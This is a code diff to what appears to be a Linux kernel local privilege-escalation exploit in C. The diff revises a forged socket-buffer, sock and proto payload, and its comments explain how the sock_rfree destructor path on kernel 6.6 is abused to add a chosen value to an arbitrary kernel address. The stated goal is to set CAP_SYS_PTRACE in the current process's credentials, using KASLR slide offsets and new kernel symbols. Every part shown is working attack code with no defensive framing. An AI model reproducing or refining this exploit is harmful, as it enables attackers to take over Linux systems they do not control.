@@ -381,10 +381,16 @@ static void build_safe_skb_common(void)
 }
 
 /*
- * sock_rfree path with a fake sock/proto.  sock_rfree also calls
- * sk_mem_uncharge(), which dereferences sk->sk_prot->memory_allocated.
- * Setting that pointer to target and using truesize=1 MiB makes
- * __sk_mem_reclaim subtract exactly 256 (one quantum) from target.
+ * sock_rfree path with a fake sock/proto.  On 6.6 sock_rfree calls
+ * __sk_mem_reduce_allocated(), which subtracts the page count from a
+ * per-CPU forward-allocation counter.  Only when that counter crosses
+ * -sysctl_mem_pcpu_rsv (256 pages) does it clear the counter and add the
+ * negative remainder to proto->memory_allocated with atomic_long.
+ * Point per_cpu_fw_alloc at the real TCP per-CPU counter and charge
+ * 65536 pages, so the counter must cross the reserve: the negative value
+ * is added to target as a 64-bit atomic_long.  With target set to
+ * cred->cap_effective this turns 0 into a mask with CAP_SYS_PTRACE set.
+ * memory_pressure stays NULL so the reclaim branch is skipped.
  */
 static void build_safe_rfree_write(unsigned long target)
 {
@@ -393,14 +399,16 @@ static void build_safe_rfree_write(unsigned long target)
 	size_t poff = KP_UDS_HEADER_LEN + KP_OFF_FAKE_PROTO;
 
 	build_safe_skb_common();
-	pl_put_u32(foff + KP_OFF_SKB_TRUESIZE, 0x100000U);
+	pl_put_u32(foff + KP_OFF_SKB_TRUESIZE, 0x10000000U);
 	pl_put_u64(foff + KP_OFF_SKB_SK, g_B + KP_OFF_FAKE_SOCK);
 	pl_put_u64(foff + KP_OFF_SKB_DESTRUCTOR,
 		   KP_SOCK_RFREE_JT + g_slide);
 	pl_put_u64(soff + KP_OFF_SOCK_SK_PROT, g_B + KP_OFF_FAKE_PROTO);
-	pl_put_u32(soff + KP_OFF_SOCK_RMEM_ALLOC, 0x100000U);
-	pl_put_u32(soff + KP_OFF_SOCK_SK_FORWARD_ALLOC, 0x100000U);
+	pl_put_u32(soff + KP_OFF_SOCK_RMEM_ALLOC, 0x20000000U);
+	pl_put_u32(soff + KP_OFF_SOCK_SK_FORWARD_ALLOC, 0U);
 	pl_put_u64(poff + KP_OFF_PROTO_MEMORY_ALLOCATED, target);
+	pl_put_u64(poff + KP_OFF_PROTO_PER_CPU_FW_ALLOC,
+		   KP_PERCPU_TCP_FW_ALLOC + g_slide);
 }
 
 /*
@@ -1533,7 +1541,7 @@ static int kernel_params_complete(void)
 	       KP_INIT_TASK != 0 && KP_PREPARE_CREDS != 0 &&
 	       KP_SOCK_RFREE_JT != 0 && KP_SOCK_WFREE_JT != 0 &&
 	       KP_CTL_ENTRY != 0 && KP_CTL_DATA != 0 &&
-	       KP_SELINUX_STATE != 0 &&
+	       KP_SELINUX_STATE != 0 && KP_PERCPU_TCP_FW_ALLOC != 0 &&
 	       KP_ANCHOR_M_NEXT_CJT != 0 &&
 	       KP_ANCHOR_CS_START_CJT != 0 &&
 	       KP_ANCHOR_BIT_WAIT_E80 != 0 &&
@@ -1554,6 +1562,7 @@ static int kernel_params_complete(void)
 	       KP_OFF_SOCK_SK_FORWARD_ALLOC != 0 &&
 	       KP_OFF_SOCK_SK_WMEM_ALLOC != 0 &&
 	       KP_OFF_PROTO_MEMORY_ALLOCATED != 0 &&
+	       KP_OFF_PROTO_PER_CPU_FW_ALLOC != 0 &&
 	       KP_OFF_SKB_SK != 0 && KP_OFF_SKB_DESTRUCTOR != 0 &&
 	       KP_OFF_SKB_TRUESIZE != 0 && KP_OFF_SKB_USERS != 0 &&
 	       KP_OFF_SKB_HEAD != 0 && KP_OFF_SKB_END != 0 &&
